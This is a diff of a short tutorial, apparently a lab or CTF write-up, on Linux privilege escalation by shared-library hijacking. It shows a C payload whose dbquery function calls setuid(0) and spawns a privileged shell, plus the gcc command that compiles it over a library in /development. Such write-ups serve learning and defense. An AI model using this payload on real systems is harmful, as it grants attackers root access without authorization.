@@ -36,14 +36,19 @@ Next, we run payroll, we should be bumped by a symbol lookup error (as the libra
 
 We noticed that the dbquery function is missing, next, we write the following as payload, replace dbquery with actual function name when in use:
 ```
+//libshared_hijack.c
 #include<stdio.h>
 #include<stdlib.h>
 #include<unistd.h>
 
-void replace_with_function_to_be_hijacked() {
+void dbquery() {
     printf("Injection Incoming\n");
     setuid(0);
     printf("Spawning Shell...\n");
     system("/bin/sh -p");
 } 
+```
+Afterward, we compile and output the .so file into the original place:
+```
+gcc -fPIC -shared -o /development/libshared.so libshared_hijack.c
 ```
